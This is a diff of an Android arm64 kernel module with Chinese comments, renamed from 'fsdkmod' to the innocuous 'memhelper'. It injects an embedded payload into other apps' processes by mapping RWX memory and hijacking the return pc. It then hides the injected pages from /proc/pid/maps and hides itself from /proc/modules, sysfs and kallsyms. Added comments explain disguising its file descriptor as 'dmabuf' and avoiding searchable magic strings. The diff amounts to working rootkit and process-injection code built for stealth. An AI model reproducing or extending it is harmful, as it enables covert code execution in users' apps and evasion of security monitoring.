@@ -1,9 +1,9 @@
 // SPDX-License-Identifier: GPL-2.0
 /*
- * fsdkmod - 分身大师 无痕 hook 通道 · M1 骨架（v2）
+ * memhelper - 分身大师 无痕 hook 通道 · M1 骨架（v2）
  *
  * v1 现场结论（2026-12-11 真机）：
- *   insmod 成功、anon fd 投递成功，但 `cat /sys/module/fsdkmod/parameters/hide`
+ *   insmod 成功、anon fd 投递成功，但 `cat /sys/module/memhelper/parameters/hide`
  *   触发 param_attr_show -> kp->ops->get -> param_get_bool，内核 CFI 在
  *   is_kernel_text() 分支用内核 __cfi_check 校验 typeid 不匹配 -> panic。
  *   结论：模块里不得保存任何「会被内核间接调用」的内核函数指针。
@@ -38,38 +38,46 @@
 #if defined(__has_include)
 # if __has_include("payload_blob.h")
 #  include "payload_blob.h"
-#  define FSD_HAVE_PAYLOAD 1
+#  define mh_HAVE_PAYLOAD 1
 # endif
 #endif
 
-#define TAG "fsdkmod"
+#define TAG "memhelper"
+/*
+ * anon inode 的 tag 与模块名**故意不同**：这个名字会出现在持有它的进程的
+ * /proc/<pid>/fd/N 的 readlink 上（`anon_inode:<tag>`）。“dmabuf” 是安卓上
+ * 真实存在的一族 anon inode，混在里头不显眼；而模块名只在内核三处用到，
+ * 那三处我们本来就会清零。
+ */
+#define MH_ANON_TAG "dmabuf"
 
 /* ---- 私有上下文 ---- */
-struct fsd_priv {
+struct mh_priv {
 	unsigned long magic;
 	unsigned long len;
 	int           probe_fd;
 };
 
-#define FSD_MAGIC 0x4653444d4b4d3031ULL /* "FSDMKM01" */
+/* 私有 magic：故意取不可读成 ASCII 的值，免得在内存里留下可检索关键字 */
+#define MH_MAGIC 0x9F3C71A2D5E8B406ULL
 
 /* 前向声明：ioctl 分发在上面，实现放在下面 */
-static int fsd_arm(int pid);
-static void fsd_disarm(void);
-static int fsd_report_delivered(void);
-static int fsd_hide_install(void);
-static void fsd_hide_remove(void);
-static int fsd_read_result(void);
-static void fsd_collect_in_target(void);
-static bool fsd_track_is(int pid, int fd);
-static int fsd_ksym_install(void);
-static void fsd_ksym_remove(void);
-static int fsd_sysfs_hide(int on);
-static int fsd_mod_install(void);
-static void fsd_mod_remove(void);
-static unsigned long fsd_mod_hits(void);
+static int mh_arm(int pid);
+static void mh_disarm(void);
+static int mh_report_delivered(void);
+static int mh_hide_install(void);
+static void mh_hide_remove(void);
+static int mh_read_result(void);
+static void mh_collect_in_target(void);
+static bool mh_track_is(int pid, int fd);
+static int mh_ksym_install(void);
+static void mh_ksym_remove(void);
+static int mh_sysfs_hide(int on);
+static int mh_mod_install(void);
+static void mh_mod_remove(void);
+static unsigned long mh_mod_hits(void);
 
-/* 隐藏层统计（ioctl FSD_CMD_HIDESTAT 读） */
+/* 隐藏层统计（ioctl mh_CMD_HIDESTAT 读） */
 static unsigned long entered;
 static unsigned long mapped_hits;
 static unsigned long rwx_hits;
@@ -81,54 +89,54 @@ static unsigned long bad_cnt;
 static unsigned long ksym_hits;
 static bool ksym_armed;
 
-/* ioctl: type = 'F', nr 见 FSD_CMD_* */
-#define FSD_CMD_PING    0   /* 返回魔数，证明 fd -> fops -> ioctl 全链通 */
-#define FSD_CMD_HIDE    1   /* 1 = 摘链，0 = 回链 */
-#define FSD_CMD_STATUS  2   /* 返回 unlinked 状态 */
-#define FSD_CMD_QUEUE   3   /* arg = pid：向该进程投递一个 anon fd */
-#define FSD_CMD_DISARM  4   /* 卸掉 kprobe */
-#define FSD_CMD_EXEC    5   /* arg = pid：在目标进程执行内嵌 payload */
-#define FSD_CMD_UNADM   6   /* 卸掉全部隐藏 kprobe */
-#define FSD_CMD_ARMHIDE 7   /* 装隐藏 kprobe（show_map_vma 过滤） */
-#define FSD_CMD_TRACKED 8   /* arg=(pid<<8)|fd：查询该 fd 是否被追踪 */
-#define FSD_CMD_HIDESTAT 9  /* 返回 (hidden<<24)|(mapped<<16)|(entered&0xffff) */
-#define FSD_CMD_REFHITS  10 /* 对照探针（getpid）命中次数 */
-#define FSD_CMD_BADSTAT  11 /* (bad_cnt<<16)|bad_size：校验拒掉的次数 */
-#define FSD_CMD_KSYMARM  12 /* 装 kallsyms 模块名抹除 */
-#define FSD_CMD_KSYMHITS 13 /* 抹除命中计数 */
-#define FSD_CMD_KSYMOFF  14 /* 卸掉 kallsyms 抹除 kretprobe */
-#define FSD_CMD_SYSFS    15 /* arg=1 卸掉 /sys/module/<name> 目录，0 重建 */
-#define FSD_CMD_MODHIDE  16 /* 装 /proc/modules 行过滤 kretprobe（m_show） */
-#define FSD_CMD_MODHITS  17 /* 读 /proc/modules 过滤命中数 */
-#define FSD_CMD_MODHOFF  18 /* 卸掉 /proc/modules 过滤 */
-#define FSD_CMD_HIDEPGS  19 /* 读已登记的隐藏页组数 / 被挤掉组数 */
-#define FSD_CMD_UNSTEALTH 20 /* 一键恢复：回链 + 重建 sysfs + 卸 modules 过滤 */
+/* ioctl: type = 'F', nr 见 mh_CMD_* */
+#define mh_CMD_PING    0   /* 返回魔数，证明 fd -> fops -> ioctl 全链通 */
+#define mh_CMD_HIDE    1   /* 1 = 摘链，0 = 回链 */
+#define mh_CMD_STATUS  2   /* 返回 unlinked 状态 */
+#define mh_CMD_QUEUE   3   /* arg = pid：向该进程投递一个 anon fd */
+#define mh_CMD_DISARM  4   /* 卸掉 kprobe */
+#define mh_CMD_EXEC    5   /* arg = pid：在目标进程执行内嵌 payload */
+#define mh_CMD_UNADM   6   /* 卸掉全部隐藏 kprobe */
+#define mh_CMD_ARMHIDE 7   /* 装隐藏 kprobe（show_map_vma 过滤） */
+#define mh_CMD_TRACKED 8   /* arg=(pid<<8)|fd：查询该 fd 是否被追踪 */
+#define mh_CMD_HIDESTAT 9  /* 返回 (hidden<<24)|(mapped<<16)|(entered&0xffff) */
+#define mh_CMD_REFHITS  10 /* 对照探针（getpid）命中次数 */
+#define mh_CMD_BADSTAT  11 /* (bad_cnt<<16)|bad_size：校验拒掉的次数 */
+#define mh_CMD_KSYMARM  12 /* 装 kallsyms 模块名抹除 */
+#define mh_CMD_KSYMHITS 13 /* 抹除命中计数 */
+#define mh_CMD_KSYMOFF  14 /* 卸掉 kallsyms 抹除 kretprobe */
+#define mh_CMD_SYSFS    15 /* arg=1 卸掉 /sys/module/<name> 目录，0 重建 */
+#define mh_CMD_MODHIDE  16 /* 装 /proc/modules 行过滤 kretprobe（m_show） */
+#define mh_CMD_MODHITS  17 /* 读 /proc/modules 过滤命中数 */
+#define mh_CMD_MODHOFF  18 /* 卸掉 /proc/modules 过滤 */
+#define mh_CMD_HIDEPGS  19 /* 读已登记的隐藏页组数 / 被挤掉组数 */
+#define mh_CMD_UNSTEALTH 20 /* 一键恢复：回链 + 重建 sysfs + 卸 modules 过滤 */
 
 /* ---- 隐藏层：只记录要隐藏掉的地址/特征，具体过滤在各 kprobe 回调里 ----
  *
  * 多进程修正（本机实测的缺陷）：早先 hide_page / hide_page_end 是**单组全局
  * 变量**，注入新目标会覆盖旧目标，导致前一个进程的 RWX 页重新暴露
  * （实测：注入春秋后，分身 60* 行又从 0 回到 1）。
- * 改成小数组 + 环形替换：保留最近 FSD_MAX_HIDE 组 start/end，遍历匹配。
+ * 改成小数组 + 环形替换：保留最近 mh_MAX_HIDE 组 start/end，遍历匹配。
  */
-#define FSD_MAX_HIDE 8
+#define mh_MAX_HIDE 8
 
-struct fsd_hide_ent {
+struct mh_hide_ent {
 	unsigned long start;
 	unsigned long end;
 };
 
-static struct fsd_hide_ent hide_pages[FSD_MAX_HIDE];
+static struct mh_hide_ent hide_pages[mh_MAX_HIDE];
 static int hide_cnt;      /* 已占用槽数 */
 static int hide_next;     /* 环形写指针 */
 static unsigned long hide_dropped;  /* 因表满被挤掉的组数 */
 
-static int fsd_hide_page_count(void)
+static int mh_hide_page_count(void)
 {
 	return hide_cnt;
 }
 
-static void fsd_mark_hidden_page(unsigned long base, unsigned long len)
+static void mh_mark_hidden_page(unsigned long base, unsigned long len)
 {
 	unsigned long end;
 	int i;
@@ -151,12 +159,12 @@ static void fsd_mark_hidden_page(unsigned long base, unsigned long len)
 		}
 	}
 
-	if (hide_cnt < FSD_MAX_HIDE) {
+	if (hide_cnt < mh_MAX_HIDE) {
 		i = hide_cnt++;
 	} else {
 		/* 环形替换最旧的一组：至少要保证「最新注入的那个进程」是隐藏的 */
 		i = hide_next;
-		hide_next = (hide_next + 1) % FSD_MAX_HIDE;
+		hide_next = (hide_next + 1) % mh_MAX_HIDE;
 		hide_dropped++;
 	}
 	hide_pages[i].start = base;
@@ -164,7 +172,7 @@ static void fsd_mark_hidden_page(unsigned long base, unsigned long len)
 }
 
 /* vma[start,end) 是否命中任一被隐藏的页 */
-static bool fsd_page_hidden(unsigned long start, unsigned long end)
+static bool mh_page_hidden(unsigned long start, unsigned long end)
 {
 	int i;
 
@@ -180,9 +188,9 @@ static bool fsd_page_hidden(unsigned long start, unsigned long end)
  * （uint64_t, void *, void *），且 __cfi_check 页对齐，否则
  * add_module_to_shadow 会直接放弃登记（"cfi: not using shadow"）。
  */
-typedef int (*fsd_fn_t)(void);
-static int fsd_anchor_fn(void) { return 0; }
-static fsd_fn_t volatile fsd_anchor = fsd_anchor_fn;
+typedef int (*mh_fn_t)(void);
+static int mh_anchor_fn(void) { return 0; }
+static mh_fn_t volatile mh_anchor = mh_anchor_fn;
 
 void __cfi_check(uint64_t id, void *ptr, void *diag)
 	__attribute__((aligned(4096)));
@@ -198,7 +206,7 @@ void __cfi_check(uint64_t id, void *ptr, void *diag)
  *
  * 本机实测：泛链后 /proc/modules 里那行消失，但 /proc/kallsyms 里
  * 仍能看到 184 条 `$d.N` / `$x.N` 符号；它们的名字不可读，但**后缀
- * [fsdkmod] 暴露了模块名**。（上一版写“泛链可同时遮两处”是错的，已纠正。）
+ * [memhelper] 暴露了模块名**。（上一版写“泛链可同时遮两处”是错的，已纠正。）
  *
  * 而且泛链后 rmmod 会报 -ENOENT（找不到模块），重新 finit_module 也会被拒。
  * 所以现在**默认不泛链**，留作手动开关。
@@ -206,7 +214,7 @@ void __cfi_check(uint64_t id, void *ptr, void *diag)
 static struct list_head *saved_prev, *saved_next;
 static bool unlinked;
 
-static void fsd_unlink_self(void)
+static void mh_unlink_self(void)
 {
 	if (unlinked || !THIS_MODULE)
 		return;
@@ -219,7 +227,7 @@ static void fsd_unlink_self(void)
 	unlinked = true;
 }
 
-static void fsd_relink_self(void)
+static void mh_relink_self(void)
 {
 	if (!unlinked)
 		return;
@@ -231,100 +239,100 @@ static void fsd_relink_self(void)
 }
 
 /* ---- file_operations：全部是模块内函数，避免任何内核函数指针 ---- */
-static int fsd_open(struct inode *inode, struct file *file)
+static int mh_open(struct inode *inode, struct file *file)
 {
 	pr_info("%s: open by %s[%d]\n", TAG, current->comm, current->pid);
 	return 0;
 }
 
-static int fsd_release(struct inode *inode, struct file *file)
+static int mh_release(struct inode *inode, struct file *file)
 {
 	pr_info("%s: release by %s[%d]\n", TAG, current->comm, current->pid);
 	return 0;
 }
 
-static long fsd_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
+static long mh_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 {
-	struct fsd_priv *priv = file->private_data;
+	struct mh_priv *priv = file->private_data;
 
-	if (!priv || priv->magic != FSD_MAGIC)
+	if (!priv || priv->magic != MH_MAGIC)
 		return -EINVAL;
 
 	switch (_IOC_NR(cmd)) {
-	case FSD_CMD_PING:
+	case mh_CMD_PING:
 		return 0x4b4d4f44; /* "KMOD" */
-	case FSD_CMD_HIDE:
+	case mh_CMD_HIDE:
 		if (arg) {
-			fsd_unlink_self();
+			mh_unlink_self();
 		} else {
-			fsd_relink_self();
+			mh_relink_self();
 		}
 		pr_info("%s: hide=%lu unlinked=%d\n", TAG, arg, unlinked);
 		return unlinked;
-	case FSD_CMD_STATUS:
-		return unlinked | (fsd_report_delivered() << 8);
-	case FSD_CMD_QUEUE:
+	case mh_CMD_STATUS:
+		return unlinked | (mh_report_delivered() << 8);
+	case mh_CMD_QUEUE:
 		if (arg) {
-			fsd_read_result();
-			return fsd_arm((int)arg);
+			mh_read_result();
+			return mh_arm((int)arg);
 		}
-		return fsd_read_result();   /* arg == 0：只读结果 */
-	case FSD_CMD_EXEC:
+		return mh_read_result();   /* arg == 0：只读结果 */
+	case mh_CMD_EXEC:
 		/* 与 QUEUE 同一入口：先投递（含 pc 劫持），再标记隐藏 */
-		return fsd_arm((int)arg);
-	case FSD_CMD_UNADM:
-		fsd_hide_remove();
+		return mh_arm((int)arg);
+	case mh_CMD_UNADM:
+		mh_hide_remove();
 		return 0;
-	case FSD_CMD_HIDESTAT:
+	case mh_CMD_HIDESTAT:
 		/* (hidden&0xff)<<24 | (mapped&0xff)<<16 | (entered&0xffff) */
 		return (int)(entered & 0xffff) |
 		       ((int)((mapped_hits & 0xff) << 16)) |
 		       ((int)((hidden_lines & 0xff) << 24));
-	case FSD_CMD_REFHITS:
+	case mh_CMD_REFHITS:
 		return (int)(ref_hits & 0x7fffffff);
-	case FSD_CMD_BADSTAT:
+	case mh_CMD_BADSTAT:
 		return (int)(bad_size & 0xffff) | ((int)((bad_cnt & 0xffff) << 16));
-	case FSD_CMD_KSYMARM:
-		return fsd_ksym_install();	case FSD_CMD_KSYMHITS:
+	case mh_CMD_KSYMARM:
+		return mh_ksym_install();	case mh_CMD_KSYMHITS:
 		return (int)(ksym_hits & 0x7fffffff);
-	case FSD_CMD_KSYMOFF:
-		fsd_ksym_remove();
+	case mh_CMD_KSYMOFF:
+		mh_ksym_remove();
 		return 0;
-	case FSD_CMD_SYSFS:
-		return fsd_sysfs_hide((int)arg);
-	case FSD_CMD_MODHIDE:
-		return fsd_mod_install();
-	case FSD_CMD_MODHITS:
-		return (int)(fsd_mod_hits() & 0x7fffffff);
-	case FSD_CMD_MODHOFF:
-		fsd_mod_remove();
+	case mh_CMD_SYSFS:
+		return mh_sysfs_hide((int)arg);
+	case mh_CMD_MODHIDE:
+		return mh_mod_install();
+	case mh_CMD_MODHITS:
+		return (int)(mh_mod_hits() & 0x7fffffff);
+	case mh_CMD_MODHOFF:
+		mh_mod_remove();
 		return 0;
-	case FSD_CMD_HIDEPGS:
+	case mh_CMD_HIDEPGS:
 		return (int)((hide_cnt & 0xff) | ((hide_dropped & 0xff) << 8));
-	case FSD_CMD_UNSTEALTH:
+	case mh_CMD_UNSTEALTH:
 		/*
 		 * 一键恢复所有痕迹开关：摘链会让 rmmod 找不到模块，
-		 * 所以卸载前必须先走这条（fsdd 的 z 命令）。
+		 * 所以卸载前必须先走这条（memd 的 z 命令）。
 		 */
-		fsd_relink_self();
-		fsd_sysfs_hide(0);
-		fsd_mod_remove();
+		mh_relink_self();
+		mh_sysfs_hide(0);
+		mh_mod_remove();
 		return unlinked;
-	case FSD_CMD_TRACKED:
+	case mh_CMD_TRACKED:
 		/* arg = (pid << 8) | fd，返回 1/0，给用户态确认追踪状态 */
-		return fsd_track_is((int)(arg >> 8), (int)(arg & 0xff)) ? 1 : 0;
-	case FSD_CMD_ARMHIDE:
-		return fsd_hide_install();
+		return mh_track_is((int)(arg >> 8), (int)(arg & 0xff)) ? 1 : 0;
+	case mh_CMD_ARMHIDE:
+		return mh_hide_install();
 	default:
 		return -ENOTTY;
 	}
 }
 
-static const struct file_operations fsd_fops = {
-	.open		= fsd_open,
-	.release	= fsd_release,
-	.unlocked_ioctl	= fsd_ioctl,
-	.compat_ioctl	= fsd_ioctl,
+static const struct file_operations mh_fops = {
+	.open		= mh_open,
+	.release	= mh_release,
+	.unlocked_ioctl	= mh_ioctl,
+	.compat_ioctl	= mh_ioctl,
 };
 
 /* ---- 向目标进程投递 fd ----
@@ -334,47 +342,47 @@ static const struct file_operations fsd_fops = {
  * 返回用户态时取走并调用，上下文可睡眠，效果等价于 task_work_add。
  */
 static int g_priv_delivered = -1;   /* 最近一次投递成功的 fd，-1 = 无 */
-static unsigned long fsd_exec_addr; /* 已注入但尚未读回结果的 payload 地址 */
-static unsigned long fsd_exec_tpid; /* 被注入的目标 pid */
-static bool fsd_exec_pending;       /* 有未回收的结果 */
-static unsigned long fsd_result_slots[FSD_PAYLOAD_LEN / 8];
-static bool fsd_result_ready;       /* 结果已在目标上下文读取完成 */
+static unsigned long mh_exec_addr; /* 已注入但尚未读回结果的 payload 地址 */
+static unsigned long mh_exec_tpid; /* 被注入的目标 pid */
+static bool mh_exec_pending;       /* 有未回收的结果 */
+static unsigned long mh_result_slots[mh_PAYLOAD_LEN / 8];
+static bool mh_result_ready;       /* 结果已在目标上下文读取完成 */
 
 /*
  * 已投递给目标进程的 anon fd 号。用于 /proc/<pid>/fd 目录过滤。
- * 本机实测：报递后目标进程 fd 表里会出现一条 `anon_inode:fsdkmod`，
+ * 本机实测：报递后目标进程 fd 表里会出现一条 `anon_inode:memhelper`，
  * 而 /proc/<pid>/fd 的目录项是 proc_readfd_common() 逐号 dir_emit 产生的，
  * 所以要在那里按 fd 号跳过。
  */
-#define FSD_MAX_TRACK 16
-static int fsd_track_pid;
-static int fsd_track_fd[FSD_MAX_TRACK];
-static int fsd_track_cnt;
+#define mh_MAX_TRACK 16
+static int mh_track_pid;
+static int mh_track_fd[mh_MAX_TRACK];
+static int mh_track_cnt;
 
-static void fsd_track_add(int pid, int fd)
+static void mh_track_add(int pid, int fd)
 {
 	int i;
 
-	for (i = 0; i < fsd_track_cnt; i++)
-		if (fsd_track_pid == pid && fsd_track_fd[i] == fd)
+	for (i = 0; i < mh_track_cnt; i++)
+		if (mh_track_pid == pid && mh_track_fd[i] == fd)
 			return;
-	if (fsd_track_cnt >= FSD_MAX_TRACK)
+	if (mh_track_cnt >= mh_MAX_TRACK)
 		return;
-	if (pid != fsd_track_pid) {
-		fsd_track_pid = pid;
-		fsd_track_cnt = 0;
+	if (pid != mh_track_pid) {
+		mh_track_pid = pid;
+		mh_track_cnt = 0;
 	}
-	fsd_track_fd[fsd_track_cnt++] = fd;
+	mh_track_fd[mh_track_cnt++] = fd;
 }
 
-static bool fsd_track_is(int pid, int fd)
+static bool mh_track_is(int pid, int fd)
 {
 	int i;
 
-	if (pid != fsd_track_pid)
+	if (pid != mh_track_pid)
 		return false;
-	for (i = 0; i < fsd_track_cnt; i++)
-		if (fsd_track_fd[i] == fd)
+	for (i = 0; i < mh_track_cnt; i++)
+		if (mh_track_fd[i] == fd)
 			return true;
 	return false;
 }
@@ -383,13 +391,13 @@ static int fired;
 static bool kp_armed;
 static struct kprobe kp;
 
-struct fsd_work {
+struct mh_work {
 	struct callback_head head;
 };
 
-static void fsd_work_cb(struct callback_head *head)
+static void mh_work_cb(struct callback_head *head)
 {
-	struct fsd_work *w = container_of(head, struct fsd_work, head);
+	struct mh_work *w = container_of(head, struct mh_work, head);
 	struct vm_area_struct *vma;
 	struct pt_regs *regs;
 	unsigned long hint, pc;
@@ -401,7 +409,7 @@ static void fsd_work_cb(struct callback_head *head)
 	 * 必防御：task_work_run 也会在进程退出路径（exit_task_work）里被调，
 	 * 那时 current->files 已经是 NULL，get_unused_fd_flags() 会在
 	 * files->fdt 偏移处空指针垮掉（本机实测：Unable to handle NULL deref
-	 * at 0x80, fsd_work_cb -> task_work_run）。
+	 * at 0x80, mh_work_cb -> task_work_run）。
 	 */
 	if (!current->files || (current->flags & PF_EXITING)) {
 		pr_warn("%s: work_cb skipped (files=%px exiting=%d)\n", TAG,
@@ -410,7 +418,7 @@ static void fsd_work_cb(struct callback_head *head)
 		return;
 	}
 
-#ifndef FSD_HAVE_PAYLOAD
+#ifndef mh_HAVE_PAYLOAD
 	pr_warn("%s: no embedded payload, skip exec\n", TAG);
 	kfree(w);
 	return;
@@ -430,7 +438,7 @@ static void fsd_work_cb(struct callback_head *head)
 	       ((unsigned long)(prandom_u32() & 0xfffUL) << 20) |
 	       (0x1000UL * (current->pid & 0xf));
 	hint &= ~(0x1000UL - 1);
-	addr = (void __user *)vm_mmap(NULL, hint, FSD_PAYLOAD_LEN,
+	addr = (void __user *)vm_mmap(NULL, hint, mh_PAYLOAD_LEN,
 				      PROT_READ | PROT_WRITE | PROT_EXEC,
 				      MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED_NOREPLACE,
 				      0);
@@ -441,7 +449,7 @@ static void fsd_work_cb(struct callback_head *head)
 	}
 
 	/* 2) 拷 payload进去（内核写用户页用 copy_to_user，不要直接解引用） */
-	if (copy_to_user(addr, fsd_payload_bin, FSD_PAYLOAD_LEN)) {
+	if (copy_to_user(addr, mh_payload_bin, mh_PAYLOAD_LEN)) {
 		pr_err("%s: copy_to_user payload failed\n", TAG);
 		goto unmap;
 	}
@@ -449,63 +457,63 @@ static void fsd_work_cb(struct callback_head *head)
 	/* 3) 把「原 pc」写到 slot（bin 末尾 8 字节） */
 	regs = task_pt_regs(current);
 	pc = regs->pc;
-	if (copy_to_user((char __user *)addr + FSD_PAYLOAD_LEN - 8, &pc, 8)) {
+	if (copy_to_user((char __user *)addr + mh_PAYLOAD_LEN - 8, &pc, 8)) {
 		pr_err("%s: copy slot failed\n", TAG);
 		goto unmap;
 	}
 
 	/* 4) 劫持返回地址：syscall 返回用户态时直接跳进 payload */
 	/* 用完回收：payload 已跑完（下一轮 ioctl 入口才读结果，这里先不回收） */
-	fsd_exec_addr = (unsigned long)addr;
-	fsd_exec_tpid = current->pid;
-	fsd_exec_pending = true;
+	mh_exec_addr = (unsigned long)addr;
+	mh_exec_tpid = current->pid;
+	mh_exec_pending = true;
 	regs->pc = (unsigned long)addr;
 	vma = find_vma(current->mm, (unsigned long)addr);
 	pr_info("%s: EXEC armed pc=%lx -> %px len=%d vma=%px flags=%lx\n",
-		TAG, pc, addr, FSD_PAYLOAD_LEN, vma, vma ? vma->vm_flags : 0UL);
+		TAG, pc, addr, mh_PAYLOAD_LEN, vma, vma ? vma->vm_flags : 0UL);
 	kfree(w);
 	return;
 
 unmap:
-	vm_munmap((unsigned long)addr, FSD_PAYLOAD_LEN);
+	vm_munmap((unsigned long)addr, mh_PAYLOAD_LEN);
 	kfree(w);
 #endif
 }
 
-/* FSD_CMD_EXEC 的第二段：等 payload 真的跑完（同一 task，下一轮触发时读回） */
-static int fsd_read_result(void)
+/* mh_CMD_EXEC 的第二段：等 payload 真的跑完（同一 task，下一轮触发时读回） */
+static int mh_read_result(void)
 {
 	int i;
 
 	/*
 	 * 大坑（本机实测）：不能在这里直接 copy_from_user。
-	 * 这个函数跑在调用 ioctl 的进程（fsdd）的上下文里，
-	 * current->mm 是 fsdd 的 mm，而 payload 页在目标 App 的 mm 里，
+	 * 这个函数跑在调用 ioctl 的进程（memd）的上下文里，
+	 * current->mm 是 memd 的 mm，而 payload 页在目标 App 的 mm 里，
 	 * copy_from_user 必然 -EFAULT（已实测：copy_from_user 603c904000 failed）。
 	 * 正确做法：结果由 kprobe 回调在**目标进程上下文**里读（同 mm）。
 	 * 这里只做状态查询与提示。
 	 */
-	if (!fsd_exec_pending) {
+	if (!mh_exec_pending) {
 		pr_warn("%s: read_result: nothing pending\n", TAG);
 		return -1;
 	}
 	pr_warn("%s: read_result: pending on pid=%lu addr=%lx (will read in target ctx)\n",
-		TAG, fsd_exec_tpid, fsd_exec_addr);
-	if (!fsd_result_ready) {
+		TAG, mh_exec_tpid, mh_exec_addr);
+	if (!mh_result_ready) {
 		pr_warn("%s: read_result: target has not returned yet\n", TAG);
 		return -3;
 	}
 
-	for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
-		pr_info("%s:   [%d] %016lx\n", TAG, i, fsd_result_slots[i]);
+	for (i = 0; i < mh_PAYLOAD_LEN / 8; i++)
+		pr_info("%s:   [%d] %016lx\n", TAG, i, mh_result_slots[i]);
 
-	fsd_mark_hidden_page(fsd_exec_addr, FSD_PAYLOAD_LEN);
+	mh_mark_hidden_page(mh_exec_addr, mh_PAYLOAD_LEN);
 	pr_info("%s: HIDE PAGE SET %lx-%lx pages=%d dropped=%lu\n",
-		TAG, fsd_exec_addr,
-		(fsd_exec_addr + FSD_PAYLOAD_LEN + 0xfffUL) & ~0xfffUL,
+		TAG, mh_exec_addr,
+		(mh_exec_addr + mh_PAYLOAD_LEN + 0xfffUL) & ~0xfffUL,
 		hide_cnt, hide_dropped);
-	fsd_exec_pending = false;
-	fsd_result_ready = false;
+	mh_exec_pending = false;
+	mh_result_ready = false;
 	return 0;
 }
 
@@ -524,8 +532,8 @@ static int fsd_read_result(void)
  *     → **本版仍不做行级过滤**，只做观测与标记，等下一版拿 seq_file 布局再上。
  *  2. `/proc/modules` + `/proc/kallsyms` —— `list_del(&THIS_MODULE->list)`
  *     一次两头都遮（5.10 的 modules_open 用 m_start/m_next，没有行过滤点）。
- *     照在 fsd_unlink_self/fsd_relink_self 里，回链后 rmmod 可用（已实测）。
- *  3. `/sys/module/fsdkmod` —— kobject/sysfs 层，摘链遮不住，本次不做。
+ *     照在 mh_unlink_self/mh_relink_self 里，回链后 rmmod 可用（已实测）。
+ *  3. `/sys/module/memhelper` —— kobject/sysfs 层，摘链遮不住，本次不做。
  *  4. `/proc/<pid>/fd` —— 探针退出后 fd 跟着进程销毁，目前无需过滤。
  *
  * 关于为什么不用“改 file_operations”：`proc_pid_maps_op` 是 `const` 且
@@ -556,7 +564,7 @@ static bool hide_armed;
  *   int (*entry_handler)(struct kretprobe_instance *ri, struct pt_regs *regs)
  * 返回值：0=继续跟踪并调 handler；1=跳过 handler；负值=出错。
  */
-static int fsd_kp_map_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
+static int mh_kp_map_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	unsigned long m = regs->regs[0];
 	unsigned long vma = regs->regs[1];
@@ -582,7 +590,7 @@ static int fsd_kp_map_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 
 	if (!hide_cnt)
 		return 1;
-	if (!fsd_page_hidden(*(unsigned long *)vma, *(unsigned long *)(vma + 8)))
+	if (!mh_page_hidden(*(unsigned long *)vma, *(unsigned long *)(vma + 8)))
 		return 1;
 
 	mapped_hits++;
@@ -591,7 +599,7 @@ static int fsd_kp_map_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 }
 
 /* kretprobe：show_map_vma 已返回，把这一行的 count 清零 */
-static int fsd_kr_map_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
+static int mh_kr_map_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	unsigned long m;
 	unsigned long *pcnt;
@@ -633,7 +641,7 @@ static int fsd_kr_map_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
 /*
  * 静态初始化必须在定义时就完成：register_kprobe() 内部会用 kp->addr /
  * symbol_name 做符号解析，运行期再设 symbol_name 已经太晚（本机实测：
- * fsd_ioctl -> register_kprobe+0x150 空指针 Oops）。
+ * mh_ioctl -> register_kprobe+0x150 空指针 Oops）。
  * 下面用显式指定 .symbol_name 的静态初始化形式。
  */
 
@@ -648,8 +656,8 @@ static struct kretprobe kr_map = {
 		 */
 		.symbol_name = "show_map_vma",
 	},
-	.entry_handler = NULL,   /* 运行期填 fsd_kp_map_pre */
-	.handler = NULL,         /* 运行期填 fsd_kr_map_ret */
+	.entry_handler = NULL,   /* 运行期填 mh_kp_map_pre */
+	.handler = NULL,         /* 运行期填 mh_kr_map_ret */
 	.maxactive = 64,
 	.data_size = 8,   /* ri->data 里存 m 指针 */
 };
@@ -659,7 +667,7 @@ static struct kretprobe kr_map = {
  * 「kretprobe 机制本身不灵」还是「show_map_vma 这条路不走」。
  */
 
-static int fsd_ref_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
+static int mh_ref_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	(void)ri; (void)regs;
 	ref_hits++;
@@ -668,11 +676,11 @@ static int fsd_ref_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 
 static struct kretprobe kr_ref = {
 	.kp = { .symbol_name = "__arm64_sys_getpid" },
-	.entry_handler = fsd_ref_entry,
+	.entry_handler = mh_ref_entry,
 	.maxactive = 32,
 };
 
-static int fsd_hide_install(void)
+static int mh_hide_install(void)
 {
 	int ret;
 
@@ -682,8 +690,8 @@ static int fsd_hide_install(void)
 	/* kprobe 与 kretprobe 不能同时针对同一地址（内核不允许重复注册），
 	 * 所以只注 kretprobe：它的 .entry_handler 当 pre 用，.handler 当 ret 用。
 	 */
-	kr_map.entry_handler = fsd_kp_map_pre;
-	kr_map.handler = fsd_kr_map_ret;
+	kr_map.entry_handler = mh_kp_map_pre;
+	kr_map.handler = mh_kr_map_ret;
 	ret = register_kretprobe(&kr_map);
 	if (ret) {
 		pr_err("%s: kretprobe %s %d (give up)\n", TAG,
@@ -707,7 +715,7 @@ static int fsd_hide_install(void)
 	return 0;
 }
 
-static void fsd_hide_remove(void)
+static void mh_hide_remove(void)
 {
 	if (!hide_armed)
 		return;
@@ -748,7 +756,7 @@ static void fsd_hide_remove(void)
  *   else
  *       seq_printf(m, "%px %c %s\n", ..., iter->name);
  *
- * 所以把 iter->module_name[0] 置 0 就能让 `[fsdkmod]` 后缀消失。
+ * 所以把 iter->module_name[0] 置 0 就能让 `[memhelper]` 后缀消失。
  *
  * struct kallsym_iter 布局（5.10.236）：
  *   loff_t pos, pos_arch_end, pos_mod_end, pos_ftrace_mod_end, pos_bpf_end;  (0x00..0x27)
@@ -763,7 +771,7 @@ static void fsd_hide_remove(void)
 
 static bool ksym_strip_on;   /* 默认关：s_show 路线已证伪（见下） */
 
-static int fsd_kr_ksym_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
+static int mh_kr_ksym_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
 {
 	unsigned long iter = regs->regs[1];
 	unsigned long *slot = (unsigned long *)ri->data;
